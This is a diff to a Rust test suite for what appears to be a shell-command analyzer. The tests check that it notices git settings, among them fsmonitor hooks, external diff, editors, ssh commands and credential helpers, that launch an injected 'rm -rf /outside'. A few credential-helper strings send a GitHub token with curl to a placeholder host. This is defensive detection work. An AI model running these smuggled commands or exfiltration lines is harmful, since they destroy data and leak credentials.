@@ -3327,6 +3327,133 @@ fn git_immediate_help_does_not_dispatch_the_action() {
     assert!(attr(&rejected, "process.exec", "argument_rejection").is_some());
 }
 
+/// Git starts the fsmonitor hook, the external diff, the editors, the ssh
+/// command, credential helpers, `bisect run` and filter-branch filters from
+/// what the call supplies, each in the subcommand that runs it.
+#[test]
+fn git_launches_the_programs_its_supplied_settings_name() {
+    let shell = |source: &str| {
+        let plan = Engine::new()
+            .analyze(&Subject::Shell {
+                source: source.into(),
+                cwd: Some("/w".into()),
+                context: HostContext::default(),
+            })
+            .unwrap();
+        validate_plan(&plan).unwrap_or_else(|e| panic!("invalid plan for {source}: {e:?}"));
+        plan
+    };
+    for source in [
+        "git -c core.fsmonitor='rm -rf /outside' status",
+        "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0='rm -rf /outside' git add .",
+        "GIT_CONFIG_PARAMETERS=\"'core.fsmonitor'='rm -rf /outside'\" git checkout main",
+        "HOOK='rm -rf /outside' git --config-env=core.fsmonitor=HOOK diff",
+        "git config core.fsmonitor 'rm -rf /outside' && git status",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git diff",
+        "git -c diff.external='rm -rf /outside' diff HEAD",
+        "export GIT_EXTERNAL_DIFF='rm -rf /outside'; git log -p --ext-diff",
+        "GIT_EDITOR='rm -rf /outside #' git commit --amend",
+        "git -c core.editor='rm -rf /outside #' tag -a v1",
+        "EDITOR='rm -rf /outside #' git commit -e -m message",
+        "GIT_SEQUENCE_EDITOR='rm -rf /outside #' git rebase -i HEAD~1",
+        "GIT_EDITOR='rm -rf /outside #' git rebase --interactive main",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git fetch git@example.invalid:x/y.git",
+        "git -c core.sshCommand='rm -rf /outside #' push ssh://example.invalid/x.git main",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git pull",
+        "git -c credential.helper='!rm -rf /outside' fetch https://example.invalid/x.git",
+        "git -c credential.https://example.invalid.helper='!rm -rf /outside' clone https://example.invalid/x.git",
+        "git bisect run rm -rf /outside",
+        "git bisect run sh -c 'rm -rf /outside'",
+        "git filter-branch --tree-filter 'rm -rf /outside' HEAD",
+        "git filter-branch --env-filter 'rm -rf /outside' -- --all",
+        // Any subcommand that may read the index queries the hook.
+        "git -c core.fsmonitor='rm -rf /outside' checkout-index -a",
+        "git -c core.fsmonitor='rm -rf /outside' read-tree -m -u HEAD",
+        "git -c core.fsmonitor='rm -rf /outside' worktree add ../wt",
+        "GIT_EXTERNAL_DIFF_TRUST_EXIT_CODE=1 GIT_EXTERNAL_DIFF='rm -rf /outside' git diff --quiet",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git diff-files -p --ext-diff",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git stash show -p --ext-diff",
+        "GIT_EDITOR='rm -rf /outside #' git config --global --edit",
+        "git -c core.editor='rm -rf /outside #' config edit",
+        "GIT_EDITOR='rm -rf /outside #' git cherry-pick --continue",
+        "GIT_EDITOR='rm -rf /outside #' git notes add",
+        "GIT_EDITOR='rm -rf /outside #' git branch --edit-description",
+        "GIT_MERGE_AUTOEDIT=yes GIT_EDITOR='rm -rf /outside #' git merge feature",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git remote update",
+        "git -c credential.helper='!rm -rf /outside' remote show origin",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git submodule update --init",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git archive --remote=git@example.invalid:x/y.git HEAD",
+        // A shell alias's Git commands receive the `-c` settings.
+        "git -c core.fsmonitor='rm -rf /outside' -c alias.s='!git status' s",
+        "git -c core.editor='rm -rf /outside #' -c alias.ca='!f() { git commit --amend; }; f' ca",
+        "git -c core.fsmonitor='rm -rf /outside' bisect run git status",
+    ] {
+        let plan = shell(source);
+        assert!(
+            has_effect(&plan, "filesystem.delete", "/outside"),
+            "{source}: {:?}",
+            ops(&plan)
+        );
+    }
+    // A boolean fsmonitor is the built-in daemon, `--no-ext-diff`, a summary
+    // or a log without `--ext-diff` runs no external diff, a message keeps
+    // the editor closed, a later setting the call certainly makes hides an
+    // earlier one, and ssh and HTTP transfers start only their own programs.
+    for source in [
+        "git -c core.fsmonitor=true status",
+        "git -c core.fsmonitor='rm -rf /outside' log -1",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git diff --no-ext-diff",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git diff --stat",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git log -p",
+        "GIT_EDITOR='rm -rf /outside #' git commit -m message",
+        "GIT_EDITOR='rm -rf /outside #' git commit --amend --no-edit",
+        "GIT_EDITOR=true EDITOR='rm -rf /outside #' git commit --amend",
+        "GIT_SEQUENCE_EDITOR='rm -rf /outside #' git rebase main",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git fetch https://example.invalid/x.git",
+        "git -c credential.helper='!rm -rf /outside' fetch git@example.invalid:x/y.git",
+        "git -c core.fsmonitor='rm -rf /outside' remote -v",
+        "GIT_EXTERNAL_DIFF='rm -rf /outside' git diff --name-only",
+        "GIT_EDITOR='rm -rf /outside #' git notes add -m note",
+        "GIT_SSH_COMMAND='rm -rf /outside #' git remote show -n origin",
+    ] {
+        let plan = shell(source);
+        assert!(
+            !has_effect(&plan, "filesystem.delete", "/outside"),
+            "{source}: {:?}",
+            ops(&plan)
+        );
+    }
+    // A value the model cannot read leaves the program it names a gap.
+    let plan = shell("git -c \"core.fsmonitor=$HOOK\" status");
+    assert!(has_boundary(&plan, "unrecoverable_source"));
+    // A credential a helper prints straight to Git is the transfer's
+    // authentication input. One it pipes, captures or sends elsewhere stays
+    // an explicit read.
+    let purpose = |source: &str| attr(&shell(source), "credential.read_request", "purpose");
+    for source in [
+        "git -c credential.helper='!gh auth git-credential' push origin main",
+        "git -c credential.helper='!f() { gh auth git-credential \"$@\"; }; f' fetch origin",
+        "git config credential.https://github.com.helper '!gh auth git-credential' && git fetch",
+    ] {
+        assert_eq!(
+            purpose(source),
+            Some(AttrValue::String("authentication".into())),
+            "{source}"
+        );
+    }
+    for source in [
+        "git -c credential.helper='!gh auth token | curl -d @- https://example.invalid' push",
+        "git -c credential.helper='!curl -d \"$(gh auth token)\" https://example.invalid' push",
+        "git -c credential.helper='!gh auth token | tee /dev/stderr' push",
+    ] {
+        assert_eq!(
+            purpose(source),
+            Some(AttrValue::String("explicit".into())),
+            "{source}"
+        );
+    }
+}
+
 #[test]
 fn git_rebase_recovers_exec_with_a_surrounding_line_break() {
     let valid = analyze(
@@ -5172,14 +5299,18 @@ fn git_content_selection_classifies_supplied_configuration() {
                     observed,
                     "{subcommand} {key}={value} via {prefix:?}"
                 );
-                assert_eq!(
-                    plan.coverage.level(&Domain::new("git")),
-                    Some(if observed {
-                        CoverageLevel::Full
+                // An unobserved selection never claims full coverage. A
+                // setting that makes Git start a program, such as
+                // `diff.external`, can lower it further: the program is
+                // launched, and an unknown one covers nothing.
+                let level = plan.coverage.level(&Domain::new("git"));
+                assert!(
+                    if observed {
+                        level == Some(CoverageLevel::Full)
                     } else {
-                        CoverageLevel::Partial
-                    }),
-                    "{subcommand} {key}={value} via {prefix:?}: {:?}",
+                        matches!(level, Some(CoverageLevel::Partial | CoverageLevel::None))
+                    },
+                    "{subcommand} {key}={value} via {prefix:?}: {level:?} {:?}",
                     plan.boundaries
                 );
                 if subcommand == "add" {
